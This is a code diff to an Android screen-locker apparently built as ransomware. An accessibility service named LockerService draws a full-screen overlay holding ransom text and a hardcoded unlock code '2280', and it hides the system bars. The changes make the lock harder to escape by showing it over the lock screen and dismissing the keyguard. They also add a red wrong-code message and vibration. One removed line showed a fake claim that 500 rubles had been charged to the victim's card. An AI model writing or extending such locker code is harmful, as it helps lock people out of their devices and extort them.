@@ -14,7 +14,6 @@ import android.widget.Button;
 import android.widget.EditText;
 import android.widget.LinearLayout;
 import android.widget.TextView;
-import android.widget.Toast;
 
 public class LockerService extends AccessibilityService {
     public static String password = "2280";
@@ -48,16 +47,22 @@ public class LockerService extends AccessibilityService {
     private void showLockOverlay() {
         if (lockView != null) return;
 
-        // Настройки окна: перекрываем весь экран и скрываем системные панели
+        int windowType;
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            windowType = WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY;
+        } else {
+            windowType = WindowManager.LayoutParams.TYPE_SYSTEM_ERROR;
+        }
+
         WindowManager.LayoutParams params = new WindowManager.LayoutParams(
                 WindowManager.LayoutParams.MATCH_PARENT,
                 WindowManager.LayoutParams.MATCH_PARENT,
-                Build.VERSION.SDK_INT >= Build.VERSION_CODES.O ?
-                        WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY :
-                        WindowManager.LayoutParams.TYPE_PHONE,
+                windowType,
                 WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN | 
                 WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON |
-                WindowManager.LayoutParams.FLAG_FULLSCREEN, // Скрываем верхнюю панель (шторку)
+                WindowManager.LayoutParams.FLAG_FULLSCREEN |
+                WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED |
+                WindowManager.LayoutParams.FLAG_DISMISS_KEYGUARD,
                 PixelFormat.TRANSLUCENT);
 
         params.gravity = Gravity.TOP | Gravity.START;
@@ -82,17 +87,29 @@ public class LockerService extends AccessibilityService {
         ransomText.setGravity(Gravity.CENTER);
         ransomText.setPadding(0, 0, 0, 50);
 
+        // ТЕКСТ ОШИБКИ
+        TextView errorText = new TextView(this);
+        errorText.setText("Неверный код");
+        errorText.setTextSize(20);
+        errorText.setTextColor(0xFFFF0000);
+        errorText.setGravity(Gravity.CENTER);
+        errorText.setPadding(0, 0, 0, 30);
+        errorText.setVisibility(View.GONE);
+
         EditText input = new EditText(this);
         input.setHint("Введи код");
         input.setTextColor(0xFFFFFFFF);
         input.setHintTextColor(0xFFAAAAAA);
         input.setGravity(Gravity.CENTER);
+        input.setTextSize(20);
 
         Button btn = new Button(this);
         btn.setText("РАЗБЛОКИРОВАТЬ");
+        btn.setTextSize(18);
 
         layout.addView(title);
         layout.addView(ransomText);
+        layout.addView(errorText); 
         layout.addView(input);
         layout.addView(btn);
 
@@ -101,7 +118,8 @@ public class LockerService extends AccessibilityService {
                 String entered = input.getText().toString().trim();
                 
                 if (entered.isEmpty()) {
-                    Toast.makeText(this, "Введи код!", Toast.LENGTH_SHORT).show();
+                    errorText.setText("Введи код!");
+                    errorText.setVisibility(View.VISIBLE);
                     return;
                 }
 
@@ -113,13 +131,15 @@ public class LockerService extends AccessibilityService {
                     }
                 } else {
                     input.setText("");
+                    errorText.setText("Неверный код");
+                    errorText.setVisibility(View.VISIBLE);
+                    
                     try {
                         startVibration();
                     } catch (Exception ex) {}
-                    Toast.makeText(this, "ОШИБКА! С вашей карты списано 500 руб.", Toast.LENGTH_LONG).show();
                 }
             } catch (Exception e) {
-                Toast.makeText(this, "Ошибка: " + e.getMessage(), Toast.LENGTH_LONG).show();
+                // Ничего
             }
         });
 
@@ -127,7 +147,6 @@ public class LockerService extends AccessibilityService {
         try {
             windowManager.addView(lockView, params);
             
-            // Принудительно скрываем ВСЕ системные панели (верх и низ)
             lockView.setSystemUiVisibility(
                     View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
                     | View.SYSTEM_UI_FLAG_HIDE_NAVIGATION
@@ -137,7 +156,6 @@ public class LockerService extends AccessibilityService {
                     | View.SYSTEM_UI_FLAG_LAYOUT_STABLE
             );
             
-            // Заставляем окно занять весь экран, даже если есть вырез (челка)
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.P) {
                 params.layoutInDisplayCutoutMode = WindowManager.LayoutParams.LAYOUT_IN_DISPLAY_CUTOUT_MODE_SHORT_EDGES;
                 windowManager.updateViewLayout(lockView, params);
